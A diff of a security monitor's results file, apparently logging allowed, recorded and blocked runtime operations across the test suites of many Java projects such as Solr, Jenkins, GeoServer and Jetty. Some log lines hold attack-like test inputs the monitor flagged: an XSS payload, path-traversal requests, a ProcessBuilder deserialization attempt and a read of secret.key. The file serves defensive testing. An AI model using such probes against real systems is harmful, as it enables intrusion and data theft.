-everyday/solr: 194 of 1617 operations, 123 kinds, notices 351 breakages
+everyday/solr: 194 of 1617 operations, 123 kinds, notices 358 breakages
   Assign ALLOW 5, Connect ALLOW 51, Connect RECORD 3, Resolve ALLOW 7, Serve ALLOW 5, UseFile ALLOW 123
   3 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.eclipse.jetty.io.ClientConnector
       [tcp://10.N.0.5:80]
       decided by: p://10.N.0.5
 
-everyday/solrcloud: 237 of 1477 operations, 141 kinds, notices 423 breakages
+everyday/solrcloud: 237 of 1477 operations, 141 kinds, notices 392 breakages
   Assign ALLOW 7, Connect ALLOW 63, Database ALLOW 2, Evaluate ALLOW 6, Query RECORD 2, Resolve ALLOW 13, Serve ALLOW 8, UseFile ALLOW 136
   2 x Query SQL for LET_IN FAR | RECORD QUERY_GRAMMAR OUTSIDE | org.apache.calcite.avatica.AvaticaStatement
       [SELECT name_s, size_i FROM shop WHERE size_i > 2 ORDER BY size_i DESC LIMIT 5]
       decided by: SELECT name_s, size_i FROM shop WHERE size_i > 2 ORDER BY size_i DESC LIMIT 5
 
-everyday/sonarqube: 219 of 2825 operations, 149 kinds, notices 666 breakages
+everyday/sonarqube: 219 of 2825 operations, 149 kinds, notices 457 breakages
   Connect ALLOW 70, Connect RECORD 4, Database ALLOW 4, Evaluate ALLOW 2, Include ALLOW 1, Load ALLOW 1, Query ALLOW 49, Resolve ALLOW 17, Serve ALLOW 7, Start ALLOW 1, UseFile ALLOW 63
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | com.sun.mail.util.SocketFetcher
       [tcp://10.N.0.23:25]
@@ -1539,10 +1539,10 @@ everyday/sonarqube: 219 of 2825 operations, 149 kinds, notices 666 breakages
       [tcp://10.N.0.24:80]
       decided by: p://10.N.0.24
 
-everyday/stirling: 468 of 3880 operations, 287 kinds, notices 259 breakages
+everyday/stirling: 468 of 3880 operations, 287 kinds, notices 275 breakages
   Assign ALLOW 4, Connect ALLOW 87, Database ALLOW 8, Evaluate ALLOW 6, Load ALLOW 3, Query ALLOW 42, Resolve ALLOW 6, Serve ALLOW 5, Start ALLOW 7, UseFile ALLOW 300
 
-everyday/thingsboard: 287 of 2665 operations, 168 kinds, notices 702 breakages
+everyday/thingsboard: 287 of 2665 operations, 168 kinds, notices 684 breakages
   Connect ALLOW 22, Connect RECORD 4, Database ALLOW 1, Evaluate ALLOW 16, Evaluate RECORD 8, Load ALLOW 7, Query ALLOW 58, Resolve ALLOW 31, Serve ALLOW 10, Start ALLOW 4, UseFile ALLOW 126
   2 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | com.sun.mail.util.SocketFetcher
       [tcp://mail.thingsboard.example:25]
@@ -1557,13 +1557,13 @@ everyday/thingsboard: 287 of 2665 operations, 168 kinds, notices 702 breakages
       [Object.defineProperty(this, 'engine', {});Object.defineProperty(this, 'context', {});delete this.__noSuchProperty__;var __it=Java.type('del...
       decided by: return msg.temperature > 80 && metadata.deviceName != "O'Brien"; // it's too hot
 
-everyday/tomcat: 269 of 2121 operations, 152 kinds, notices 532 breakages
+everyday/tomcat: 269 of 2121 operations, 152 kinds, notices 507 breakages
   Assign ALLOW 4, Connect ALLOW 52, Evaluate ALLOW 4, Include ALLOW 5, Load ALLOW 2, Resolve ALLOW 6, Serve ALLOW 17, Show ALLOW 9, UseFile ALLOW 170
   1 x UseFile LIST NOT_KNOWN for LET_IN FAR | ALLOW READ_ELSEWHERE OUTSIDE | org.apache.catalina.startup.ExpandWar
       [/usr/local/tomcat/webapps.dist/examples]
       decided by: /usr/local/tomcat/webapps.dist/examples
 
-everyday/trino: 116 of 1440 operations, 77 kinds, notices 624 breakages
+everyday/trino: 116 of 1440 operations, 77 kinds, notices 499 breakages
   Assign ALLOW 2, Connect ALLOW 43, Connect RECORD 1, Database ALLOW 2, Load ALLOW 4, Query ALLOW 10, Query RECORD 3, Resolve ALLOW 4, Serve ALLOW 9, UseFile ALLOW 38
   1 x Connect tcp for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | org.postgresql.core.PGStream
       [tcp://10.N.0.4:N]
@@ -1575,7 +1575,7 @@ everyday/trino: 116 of 1440 operations, 77 kinds, notices 624 breakages
       [select shop, string_agg(item, ' & ' order by id) as items from orders where size > 1 group by shop]
       decided by: select shop, string_agg(item, ' & ' order by id) as items from orders where size...
 
-everyday/wildfly: 288 of 3549 operations, 186 kinds, notices 365 breakages
+everyday/wildfly: 288 of 3549 operations, 186 kinds, notices 430 breakages
   Connect ALLOW 107, Database ALLOW 1, Evaluate ALLOW 1, Query ALLOW 3, Resolve ALLOW 9, Serve ALLOW 3, Start ALLOW 2, UseFile ALLOW 158, UseFile RECORD 4
   2 x UseFile WRITE TO_RUN for LET_IN FAR | RECORD DEPLOY OUTSIDE | org.jboss.vfs.VFSUtils
       [/opt/jboss/wildfly/standalone/tmp/vfs/temp/temp56a80b2c88aNa/content-5aNef18fc0e54e/WEB-INF, WEB-INF]
@@ -1584,7 +1584,7 @@ everyday/wildfly: 288 of 3549 operations, 186 kinds, notices 365 breakages
       [/opt/jboss/wildfly/standalone/tmp/vfs/temp/temp56a80b2c88aNa/content-c00bcfbc8d9bfb2d/WEB-INF, WEB-INF]
       decided by: WEB-INF
 
-everyday/xwiki: 468 of 12789 operations, 274 kinds, notices 790 breakages
+everyday/xwiki: 468 of 12789 operations, 274 kinds, notices 785 breakages
   Assign ALLOW 3, Connect ALLOW 108, Database ALLOW 1, Evaluate ALLOW 41, Evaluate RECORD 5, Include ALLOW 1, Load ALLOW 3, Query ALLOW 72, Query RECORD 6, Resolve ALLOW 5, Serve ALLOW 23, Show ALLOW 18, Show RECORD 1, Start ALLOW 2, UseFile ALLOW 179
   2 x Evaluate SCRIPT for LET_IN FAR in EXPRESSION | RECORD WRITE_CODE OUTSIDE | org.codehaus.groovy.jsr.GroovyScriptEngineImpl
       [def name = "it's ${1 + 1} o'clock" println name.toUpperCase() + new Date().format('yyyy')]
@@ -1614,19 +1614,19 @@ everyday/xwiki: 468 of 12789 operations, 274 kinds, notices 790 breakages
       [<p onclick="this.textContent = 'thanks'">]
       decided by: <p onclick="this.textContent = 'thanks'">
 
-everyday/xxljob: 53 of 236 operations, 27 kinds, notices 438 breakages
+everyday/xxljob: 53 of 236 operations, 27 kinds, notices 376 breakages
   Assign ALLOW 1, Connect ALLOW 5, Connect RECORD 3, Database ALLOW 1, Query ALLOW 28, Resolve ALLOW 3, Serve ALLOW 3, UseFile ALLOW 9
   3 x Connect http for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | com.xxl.tool.http.http.HttpRequest
       [http://10.N.0.5:80/trigger]
       decided by: http://10.N.0.5:80/
 
-everyday/xxljob2: 60 of 128 operations, 37 kinds, notices 365 breakages
+everyday/xxljob2: 60 of 128 operations, 37 kinds, notices 379 breakages
   Connect ALLOW 4, Connect RECORD 2, Database ALLOW 1, Load ALLOW 2, Query ALLOW 25, Resolve ALLOW 2, Serve ALLOW 3, UseFile ALLOW 21
   2 x Connect http for LET_IN FAR | RECORD CONNECT_PRIVATE OUTSIDE | com.xxl.job.core.util.XxlJobRemotingUtil
       [http://10.N.0.13:80/run]
       decided by: http://10.N.0.13:80/
 
-everyday/zeppelin: 300 of 4820 operations, 166 kinds, notices 1031 breakages
+everyday/zeppelin: 300 of 4820 operations, 166 kinds, notices 909 breakages
   Assign ALLOW 3, Connect ALLOW 73, Connect RECORD 3, Database ALLOW 4, Evaluate RECORD 4, Query ALLOW 6, Query RECORD 7, Resolve ALLOW 14, Serve ALLOW 4, Start ALLOW 4, Start RECORD 5, UseFile ALLOW 173
   1 x Connect http for PEER HERE in SCRIPT from outside | RECORD CONNECT_PRIVATE OUTSIDE | paragraph___c66
       [http://shop.zeppelin.example/orders]
@@ -1665,7 +1665,7 @@ everyday/zeppelin: 300 of 4820 operations, 166 kinds, notices 1031 breakages
       [date, +%Y]
       decided by: date +%Y
 
-ordinary/activemq: 482 of 36901 operations, 261 kinds, notices 256 breakages
+ordinary/activemq: 482 of 36901 operations, 261 kinds, notices 255 breakages
   Connect ALLOW 123, Create BLOCK 8, Evaluate ALLOW 2, Include ALLOW 1, Load ALLOW 7, Query ALLOW 4, Resolve ALLOW 34, Serve ALLOW 3, Start ALLOW 5, UseFile ALLOW 295
   2 x Create  for NOT_KNOWN FAR in OBJECTS | BLOCK CREATE_TYPE OUTSIDE | com.thoughtworks.xstream.mapper.CachingMapper
       [java.lang.ProcessBuilder]
@@ -1680,19 +1680,19 @@ ordinary/activemq: 482 of 36901 operations, 261 kinds, notices 256 breakages
       [java.lang.ProcessBuilder]
       decided by: java.lang.ProcessBuilder
 
-ordinary/apollo: 459 of 15657 operations, 263 kinds, notices 377 breakages
+ordinary/apollo: 459 of 15657 operations, 263 kinds, notices 347 breakages
   Connect ALLOW 145, Database ALLOW 4, Evaluate ALLOW 10, Load ALLOW 2, Query ALLOW 39, Resolve ALLOW 14, Serve ALLOW 31, Start ALLOW 6, UseFile ALLOW 208
 
-ordinary/calcite: 256 of 25244 operations, 170 kinds, notices 156 breakages
+ordinary/calcite: 256 of 25244 operations, 170 kinds, notices 140 breakages
   Connect ALLOW 50, Database ALLOW 2, Evaluate ALLOW 2, Load ALLOW 4, Query ALLOW 4, Resolve ALLOW 1, Start ALLOW 8, UseFile ALLOW 185
 
 ordinary/camel: 665 of 56751 operations, 406 kinds, notices 280 breakages
   Assign ALLOW 1, Connect ALLOW 170, Database ALLOW 7, Evaluate ALLOW 5, Load ALLOW 4, Query ALLOW 13, Resolve ALLOW 27, Serve ALLOW 14, Start ALLOW 17, UseFile ALLOW 407
 
-ordinary/camunda: 415 of 24926 operations, 241 kinds, notices 235 breakages
+ordinary/camunda: 415 of 24926 operations, 241 kinds, notices 231 breakages
   Connect ALLOW 150, Database ALLOW 4, Evaluate ALLOW 9, Include ALLOW 6, Load ALLOW 4, Query ALLOW 8, Resolve ALLOW 9, Serve ALLOW 1, Start ALLOW 6, UseFile ALLOW 218
 
-ordinary/curator: 311 of 25537 operations, 192 kinds, notices 342 breakages
+ordinary/curator: 311 of 25537 operations, 192 kinds, notices 326 breakages
   Connect ALLOW 59, Evaluate ALLOW 3, Load ALLOW 2, Resolve ALLOW 15, Start ALLOW 8, UseFile ALLOW 224
   1 x Connect tcp for PEER HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.zookeeper.server.quorum.Learner
       [tcp://N.0.0.1:N]
@@ -1701,7 +1701,7 @@ ordinary/curator: 311 of 25537 operations, 192 kinds, notices 342 breakages
       [tcp://N.0.0.1:N]
       decided by: N.0.0.1:N
 
-ordinary/cxf: 867 of 30817 operations, 517 kinds, notices 581 breakages
+ordinary/cxf: 867 of 30817 operations, 517 kinds, notices 543 breakages
   Assign ALLOW 7, Connect ALLOW 324, Evaluate ALLOW 4, Include ALLOW 16, Load ALLOW 8, Query ALLOW 9, Resolve ALLOW 31, Serve ALLOW 27, Start ALLOW 7, UseFile ALLOW 434
   2 x Connect http for NOT_KNOWN HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.cxf.transport.http.HttpClientHTTPConduit
       [http://localhost:N/echo/service?wsdl]
@@ -1710,10 +1710,10 @@ ordinary/cxf: 867 of 30817 operations, 517 kinds, notices 581 breakages
       [/work/src/rt/transports/http/target/surefire]
       decided by: /work/src/rt/transports/http/target/surefire
 
-ordinary/dolphinscheduler: 280 of 8942 operations, 173 kinds, notices 286 breakages
+ordinary/dolphinscheduler: 280 of 8942 operations, 173 kinds, notices 269 breakages
   Connect ALLOW 79, Database ALLOW 2, Evaluate ALLOW 2, Load ALLOW 1, Query ALLOW 27, Resolve ALLOW 4, Serve ALLOW 6, Start ALLOW 2, UseFile ALLOW 157
 
-ordinary/dropwizard: 479 of 12414 operations, 274 kinds, notices 326 breakages
+ordinary/dropwizard: 479 of 12414 operations, 274 kinds, notices 318 breakages
   Connect ALLOW 152, Database ALLOW 5, Evaluate ALLOW 4, Load ALLOW 3, Query ALLOW 15, Resolve ALLOW 20, Serve ALLOW 18, Start ALLOW 9, UseFile ALLOW 253
 
 ordinary/dubbo: 222 of 10086 operations, 137 kinds, notices 89 breakages
@@ -1722,10 +1722,10 @@ ordinary/dubbo: 222 of 10086 operations, 137 kinds, notices 89 breakages
 ordinary/flink: 266 of 26152 operations, 150 kinds, notices 129 breakages
   Connect ALLOW 57, Evaluate ALLOW 2, Load ALLOW 6, Resolve ALLOW 11, Start ALLOW 2, UseFile ALLOW 188
 
-ordinary/flowable: 312 of 27369 operations, 164 kinds, notices 282 breakages
+ordinary/flowable: 312 of 27369 operations, 164 kinds, notices 306 breakages
   Connect ALLOW 85, Database ALLOW 5, Evaluate ALLOW 6, Include ALLOW 2, Load ALLOW 5, Query ALLOW 29, Resolve ALLOW 2, Serve ALLOW 7, Start ALLOW 4, UseFile ALLOW 167
 
-ordinary/geoserver: 1325 of 541032 operations, 728 kinds, notices 679 breakages
+ordinary/geoserver: 1325 of 541032 operations, 728 kinds, notices 682 breakages
   Assign ALLOW 5, Connect ALLOW 319, Connect BLOCK 3, Connect RECORD 4, Database ALLOW 9, Evaluate ALLOW 4, Include ALLOW 15, Include BLOCK 2, Load ALLOW 6, Query ALLOW 47, Resolve ALLOW 19, Serve ALLOW 16, Start ALLOW 11, UseFile ALLOW 863, UseFile RECORD 2
   1 x Connect file for NOT_KNOWN SEEMS_HERE | BLOCK CONNECT_INSIDE OUTSIDE | org.geoserver.wms.legendgraphic.GetLegendGraphicKvpReader
       [file:/this/file/should/not/exist"><a xmlns:a='http://www.w3.org/N/xhtml'><a:body onload="alert('xss')"/></a></ServiceException><ServiceExce...
@@ -1755,10 +1755,10 @@ ordinary/geoserver: 1325 of 541032 operations, 728 kinds, notices 679 breakages
       [/work/src/src/main/target/test-classes/org/geoserver/data/test/externalEntities.sld]
       decided by: /work/src/src/main/target/test-classes/org/geoserver/data/test/externalEntities....
 
-ordinary/hadoop-common: 388 of 25356 operations, 237 kinds, notices 211 breakages
+ordinary/hadoop-common: 388 of 25356 operations, 237 kinds, notices 209 breakages
   Assign ALLOW 1, Connect ALLOW 51, Evaluate ALLOW 2, Load ALLOW 1, Query ALLOW 1, Resolve ALLOW 34, Serve ALLOW 2, Start ALLOW 41, UseFile ALLOW 255
 
-ordinary/halo: 437 of 27215 operations, 281 kinds, notices 326 breakages
+ordinary/halo: 437 of 27215 operations, 281 kinds, notices 320 breakages
   Connect ALLOW 73, Evaluate ALLOW 3, Load ALLOW 6, Query ALLOW 2, Resolve ALLOW 9, Start ALLOW 3, UseFile ALLOW 341
   2 x UseFile DELETE NOT_KNOWN | ALLOW WRITE_ELSEWHERE CONTENT | org.mockito.internal.util.reflection.InstrumentationMemberAccessor
       [/tmp/junit-N/pat_id_rsaN.tmp]
@@ -1770,13 +1770,13 @@ ordinary/halo: 437 of 27215 operations, 281 kinds, notices 326 breakages
       [/tmp/junit-N/pat_id_rsaN.tmp]
       decided by: /tmp/junit-N/pat_id_rsaN.tmp
 
-ordinary/hibernate-orm: 390 of 38253 operations, 232 kinds, notices 281 breakages
+ordinary/hibernate-orm: 390 of 38253 operations, 232 kinds, notices 280 breakages
   Connect ALLOW 90, Database ALLOW 4, Evaluate ALLOW 2, Load ALLOW 5, Query ALLOW 8, Resolve ALLOW 1, Start ALLOW 6, UseFile ALLOW 274
   2 x UseFile WRITE NOT_KNOWN in SCRIPT | ALLOW WRITE_ELSEWHERE CONTENT | org.gradle.api.internal.file.AbstractFileTreeElement
       [/work/src/hibernate-testing/target/tmp/.cache/expanded/zip_NccbNf78cNbNdNf/jacocoagent.jar]
       decided by: /work/src/hibernate-testing/target/tmp/.cache/expanded/zip_NccbNf78cNbNdNf/jacoc...
 
-ordinary/javalin: 358 of 6397 operations, 221 kinds, notices 363 breakages
+ordinary/javalin: 358 of 6397 operations, 221 kinds, notices 367 breakages
   Connect ALLOW 90, Load ALLOW 2, Resolve ALLOW 14, Serve ALLOW 24, Serve BLOCK 1, Start ALLOW 7, UseFile ALLOW 220
   3 x Serve CLIENT for NOT_KNOWN HERE | ALLOW MISLEAD_CHECK OUTSIDE | jakarta.servlet.http.HttpServlet
       [/%Ne%Ne/secret.txt]
@@ -1788,7 +1788,7 @@ ordinary/javalin: 358 of 6397 operations, 221 kinds, notices 363 breakages
       [/work/src/javalin/target/kotlin-ic/compile/shrunk-classpath-snapshot.bin]
       decided by: /work/src/javalin/target/kotlin-ic/compile/shrunk-classpath-snapshot.bin
 
-ordinary/jenkins: 1086 of 1768167 operations, 586 kinds, notices 639 breakages
+ordinary/jenkins: 1086 of 1768167 operations, 586 kinds, notices 589 breakages
   Assign ALLOW 4, Connect ALLOW 345, Connect BLOCK 2, Connect RECORD 2, Evaluate ALLOW 36, Evaluate BLOCK 1, Load ALLOW 8, Query ALLOW 2, Resolve ALLOW 30, Serve ALLOW 13, Start ALLOW 24, UseFile ALLOW 617, UseFile BLOCK 2
   2 x Connect file for STRANGER FAR | BLOCK READ_ELSEWHERE OUTSIDE | hudson.remoting.RemoteClassLoader
       [file:/work/src/test/target/j%20hN/secret.key]
@@ -1803,7 +1803,7 @@ ordinary/jenkins: 1086 of 1768167 operations, 586 kinds, notices 639 breakages
       [/work/src/test/target/webrootN/WEB-INF/lib/args4j-2.37.jar]
       decided by: /work/src/test/target/webrootN/WEB-INF/lib/args4j-2.37.jar
 
-ordinary/jetty: 579 of 48976 operations, 323 kinds, notices 378 breakages
+ordinary/jetty: 579 of 48976 operations, 323 kinds, notices 372 breakages
   Assign ALLOW 2, Connect ALLOW 129, Evaluate ALLOW 2, Include ALLOW 6, Load ALLOW 1, Resolve ALLOW 56, Serve ALLOW 50, Serve BLOCK 8, Start ALLOW 5, UseFile ALLOW 320
   3 x Serve CLIENT for NOT_KNOWN HERE | ALLOW MISLEAD_CHECK OUTSIDE | jakarta.servlet.http.HttpServlet
       [/hello/..;/world]
@@ -1824,40 +1824,40 @@ ordinary/jgit: 530 of 932646 operations, 286 kinds, notices 294 breakages
       [/work/home/user/grapes/resolved-caller-all-caller-working42.properties]
       decided by: /work/home/user/grapes/resolved-caller-all-caller-working42.properties
 
-ordinary/jmeter: 444 of 12049 operations, 262 kinds, notices 275 breakages
+ordinary/jmeter: 444 of 12049 operations, 262 kinds, notices 278 breakages
   Connect ALLOW 125, Evaluate ALLOW 4, Load ALLOW 4, Query ALLOW 6, Resolve ALLOW 15, Serve ALLOW 5, Start ALLOW 9, UseFile ALLOW 276
 
-ordinary/kafka: 578 of 339108 operations, 295 kinds, notices 322 breakages
+ordinary/kafka: 578 of 339108 operations, 295 kinds, notices 328 breakages
   Assign ALLOW 2, Connect ALLOW 106, Evaluate ALLOW 2, Load ALLOW 8, Query ALLOW 2, Resolve ALLOW 17, Serve ALLOW 5, Start ALLOW 16, UseFile ALLOW 420
   2 x UseFile DELETE NOT_KNOWN | ALLOW WRITE_ELSEWHERE CONTENT | org.codehaus.groovy.vmplugin.v8.IndyInterface
       [/work/src/clients/clients-integration-tests/build/reports/testOutput/org.apache.kafka.clients.consumer.PlaintextConsumerTest.testClassicCon...
       decided by: /work/src/clients/clients-integration-tests/build/reports/testOutput/org.apache....
 
-ordinary/keycloak: 243 of 6936 operations, 158 kinds, notices 80 breakages
+ordinary/keycloak: 243 of 6936 operations, 158 kinds, notices 85 breakages
   Connect ALLOW 66, Load ALLOW 1, Query ALLOW 2, Resolve ALLOW 11, Start ALLOW 2, UseFile ALLOW 161
 
-ordinary/liquibase: 315 of 14391 operations, 202 kinds, notices 126 breakages
+ordinary/liquibase: 315 of 14391 operations, 202 kinds, notices 134 breakages
   Connect ALLOW 79, Database ALLOW 5, Evaluate ALLOW 2, Load ALLOW 1, Query ALLOW 6, Resolve ALLOW 5, Start ALLOW 2, UseFile ALLOW 215
 
-ordinary/maven-core: 321 of 19410 operations, 178 kinds, notices 99 breakages
+ordinary/maven-core: 321 of 19410 operations, 178 kinds, notices 97 breakages
   Connect ALLOW 48, Evaluate ALLOW 4, Load ALLOW 1, Resolve ALLOW 6, Start ALLOW 4, UseFile ALLOW 258
 
-ordinary/mybatis-3: 322 of 27059 operations, 202 kinds, notices 145 breakages
+ordinary/mybatis-3: 322 of 27059 operations, 202 kinds, notices 160 breakages
   Connect ALLOW 64, Database ALLOW 9, Evaluate ALLOW 4, Load ALLOW 3, Query ALLOW 24, Resolve ALLOW 3, Start ALLOW 6, UseFile ALLOW 209
 
-ordinary/mybatis-pagehelper: 127 of 1666 operations, 82 kinds, notices 98 breakages
+ordinary/mybatis-pagehelper: 127 of 1666 operations, 82 kinds, notices 87 breakages
   Connect ALLOW 27, Database ALLOW 6, Load ALLOW 1, Query ALLOW 6, Resolve ALLOW 1, Start ALLOW 1, UseFile ALLOW 85
 
-ordinary/mybatis-plus: 311 of 7591 operations, 189 kinds, notices 208 breakages
+ordinary/mybatis-plus: 311 of 7591 operations, 189 kinds, notices 193 breakages
   Connect ALLOW 56, Database ALLOW 13, Load ALLOW 4, Query ALLOW 10, Resolve ALLOW 1, Start ALLOW 6, UseFile ALLOW 221
 
-ordinary/nacos: 431 of 18703 operations, 249 kinds, notices 224 breakages
+ordinary/nacos: 431 of 18703 operations, 249 kinds, notices 223 breakages
   Assign ALLOW 2, Connect ALLOW 110, Database ALLOW 5, Evaluate ALLOW 1, Load ALLOW 5, Query ALLOW 6, Resolve ALLOW 17, Serve ALLOW 21, Start ALLOW 4, UseFile ALLOW 260
 
-ordinary/nifi: 474 of 26765 operations, 309 kinds, notices 222 breakages
+ordinary/nifi: 474 of 26765 operations, 309 kinds, notices 239 breakages
   Connect ALLOW 90, Database ALLOW 5, Evaluate ALLOW 4, Load ALLOW 4, Query ALLOW 16, Resolve ALLOW 27, Serve ALLOW 3, Start ALLOW 19, UseFile ALLOW 306
 
-ordinary/ofbiz: 525 of 22782 operations, 341 kinds, notices 485 breakages
+ordinary/ofbiz: 525 of 22782 operations, 341 kinds, notices 464 breakages
   Connect ALLOW 177, Database ALLOW 4, Evaluate ALLOW 23, Include ALLOW 5, Load ALLOW 6, Query ALLOW 37, Resolve ALLOW 3, Serve ALLOW 2, Start ALLOW 10, UseFile ALLOW 258
   1 x UseFile DELETE NOT_KNOWN | ALLOW WRITE_ELSEWHERE CONTENT | java_io_File
       [/work/home/user/daemon/8.14.7/daemon-46.out.log]
@@ -1866,31 +1866,31 @@ ordinary/ofbiz: 525 of 22782 operations, 341 kinds, notices 485 breakages
       [/work/src/runtime/logs/test-results/html/index.html]
       decided by: /work/src/runtime/logs/test-results/html/index.html
 
-ordinary/openmrs: 466 of 22609 operations, 264 kinds, notices 132 breakages
+ordinary/openmrs: 466 of 22609 operations, 264 kinds, notices 120 breakages
   Connect ALLOW 166, Database ALLOW 12, Evaluate ALLOW 2, Load ALLOW 5, Query ALLOW 21, Resolve ALLOW 5, Serve ALLOW 1, Start ALLOW 6, UseFile ALLOW 248
 
-ordinary/pdfbox: 184 of 4249 operations, 108 kinds, notices 78 breakages
+ordinary/pdfbox: 184 of 4249 operations, 108 kinds, notices 86 breakages
   Connect ALLOW 31, Load ALLOW 1, Resolve ALLOW 2, Start ALLOW 2, UseFile ALLOW 148
 
-ordinary/poi: 470 of 48381 operations, 269 kinds, notices 313 breakages
+ordinary/poi: 470 of 48381 operations, 269 kinds, notices 307 breakages
   Connect ALLOW 58, Evaluate ALLOW 2, Load ALLOW 5, Query ALLOW 6, Resolve ALLOW 3, Start ALLOW 3, UseFile ALLOW 393
   2 x UseFile WRITE NOT_KNOWN in SCRIPT | ALLOW WRITE_ELSEWHERE CONTENT | org.gradle.api.internal.file.AbstractFileTreeElement
       [/work/src/poi/build/tmp/.cache/expanded/zip_NccbNf78cNbNdNf/jacocoagent.jar]
       decided by: /work/src/poi/build/tmp/.cache/expanded/zip_NccbNf78cNbNdNf/jacocoagent.jar
 
-ordinary/quartz: 383 of 10809 operations, 215 kinds, notices 200 breakages
+ordinary/quartz: 383 of 10809 operations, 215 kinds, notices 214 breakages
   Connect ALLOW 76, Database ALLOW 17, Load ALLOW 4, Query ALLOW 34, Resolve ALLOW 17, Start ALLOW 8, UseFile ALLOW 227
 
-ordinary/rocketmq: 295 of 25161 operations, 165 kinds, notices 89 breakages
+ordinary/rocketmq: 295 of 25161 operations, 165 kinds, notices 92 breakages
   Connect ALLOW 42, Load ALLOW 6, Resolve ALLOW 17, Start ALLOW 5, UseFile ALLOW 225
 
-ordinary/shardingsphere: 240 of 20358 operations, 135 kinds, notices 103 breakages
+ordinary/shardingsphere: 240 of 20358 operations, 135 kinds, notices 111 breakages
   Connect ALLOW 58, Database ALLOW 2, Evaluate ALLOW 2, Load ALLOW 2, Resolve ALLOW 2, Start ALLOW 6, UseFile ALLOW 168
 
-ordinary/shiro: 680 of 29116 operations, 412 kinds, notices 327 breakages
+ordinary/shiro: 680 of 29116 operations, 412 kinds, notices 330 breakages
   Connect ALLOW 232, Database ALLOW 1, Evaluate ALLOW 9, Include ALLOW 2, Load ALLOW 5, Query ALLOW 11, Resolve ALLOW 8, Serve ALLOW 19, Start ALLOW 4, UseFile ALLOW 389
 
-ordinary/solr: 757 of 174030 operations, 424 kinds, notices 423 breakages
+ordinary/solr: 757 of 174030 operations, 424 kinds, notices 422 breakages
   Assign ALLOW 4, Connect ALLOW 208, Evaluate ALLOW 2, Load ALLOW 3, Query ALLOW 6, Resolve ALLOW 26, Serve ALLOW 6, Start ALLOW 9, UseFile ALLOW 493
   1 x Connect http for NOT_KNOWN HERE | ALLOW CONNECT_INSIDE OUTSIDE | org.apache.solr.common.util.ContentStreamBase
       [http://N.0.0.1:N/solr/collection1/select?q=*:*&fl=id&wt=csv]
@@ -1899,16 +1899,16 @@ ordinary/solr: 757 of 174030 operations, 424 kinds, notices 423 breakages
       [tcp://N.0.0.1:N]
       decided by: p://N.0.0.1:N
 
-ordinary/spring-batch: 223 of 7861 operations, 150 kinds, notices 111 breakages
+ordinary/spring-batch: 223 of 7861 operations, 150 kinds, notices 120 breakages
   Connect ALLOW 56, Database ALLOW 7, Evaluate ALLOW 4, Load ALLOW 4, Query ALLOW 12, Resolve ALLOW 1, Start ALLOW 3, UseFile ALLOW 136
 
-ordinary/spring-boot: 1070 of 60935 operations, 599 kinds, notices 451 breakages
+ordinary/spring-boot: 1070 of 60935 operations, 599 kinds, notices 439 breakages
   Connect ALLOW 317, Database ALLOW 11, Evaluate ALLOW 17, Include ALLOW 2, Load ALLOW 10, Query ALLOW 55, Resolve ALLOW 34, Serve ALLOW 50, Start ALLOW 15, UseFile ALLOW 559
   2 x UseFile READ NOT_KNOWN in SCRIPT | ALLOW READ_PRIVATE CONTENT | com.google.common.io.Files
       [/sys/fs/cgroup/memory.current]
       decided by: /sys/fs/cgroup/memory.current
 
-ordinary/spring-cloud-gateway: 490 of 15438 operations, 299 kinds, notices 391 breakages
+ordinary/spring-cloud-gateway: 490 of 15438 operations, 299 kinds, notices 384 breakages
   Connect ALLOW 169, Evaluate ALLOW 4, Load ALLOW 4, Resolve ALLOW 34, Serve ALLOW 16, Start ALLOW 11, UseFile ALLOW 252
   2 x Connect file for PEER HERE | ALLOW READ_ELSEWHERE OUTSIDE | kotlin.collections.CollectionsKt___CollectionsKt
       [file:/work/home/user/repository/org/jetbrains/kotlin/kotlin-reflect/1.6.10/kotlin-reflect-1.6.10.jar]
@@ -1932,7 +1932,7 @@ ordinary/spring-cloud-gateway: 490 of 15438 operations, 299 kinds, notices 391 b
       [http://localhost:N/hello]
       decided by: http://localhost:N
 
-ordinary/spring-data-relational: 340 of 14715 operations, 205 kinds, notices 287 breakages
+ordinary/spring-data-relational: 340 of 14715 operations, 205 kinds, notices 286 breakages
   Connect ALLOW 73, Database ALLOW 2, Evaluate ALLOW 4, Load ALLOW 2, Query ALLOW 4, Resolve ALLOW 2, Start ALLOW 12, UseFile ALLOW 241
   2 x Connect file for PEER HERE | ALLOW READ_ELSEWHERE OUTSIDE | kotlin.collections.CollectionsKt___CollectionsKt
       [file:/work/home/user/repository/org/jetbrains/kotlin/kotlin-reflect/1.6.10/kotlin-reflect-1.6.10.jar]
@@ -1950,10 +1950,10 @@ ordinary/spring-data-relational: 340 of 14715 operations, 205 kinds, notices 287
       [file:/work/home/user/repository/org/jetbrains/kotlin/kotlin-stdlib/2.4.21/kotlin-stdlib-2.4.21.jar]
       decided by: file:/work/home/user/repository/org/jetbrains/kotlin/kotlin-stdlib/2.4.21/kotlin...
 
-ordinary/spring-framework: 416 of 24823 operations, 243 kinds, notices 221 breakages
+ordinary/spring-framework: 416 of 24823 operations, 243 kinds, notices 216 breakages
   Connect ALLOW 77, Evaluate ALLOW 2, Load ALLOW 5, Resolve ALLOW 6, Start ALLOW 12, UseFile ALLOW 314
 
-ordinary/spring-integration: 527 of 20446 operations, 311 kinds, notices 447 breakages
+ordinary/spring-integration: 527 of 20446 operations, 311 kinds, notices 404 breakages
   Connect ALLOW 111, Database ALLOW 6, Evaluate ALLOW 15, Load ALLOW 8, Query ALLOW 12, Resolve ALLOW 20, Serve ALLOW 5, Start ALLOW 16, UseFile ALLOW 334
   1 x Load LIBRARY in SCRIPT | ALLOW LOAD_CODE CONTENT | com.oracle.truffle.polyglot.JDKSupport
       [/work/home/user/org.graalvm.polyglot/engine/libtruffleattach/bdNe92b39e68d73df9daf7c2dbNfcfe68dNc28a0d8bNdNec/bin/libtruffleattach.so]
@@ -1971,7 +1971,7 @@ ordinary/spring-integration: 527 of 20446 operations, 311 kinds, notices 447 bre
       [/work/home/user/org.graalvm.polyglot/engine/libtruffleattach/N/bin/libtruffleattach.so]
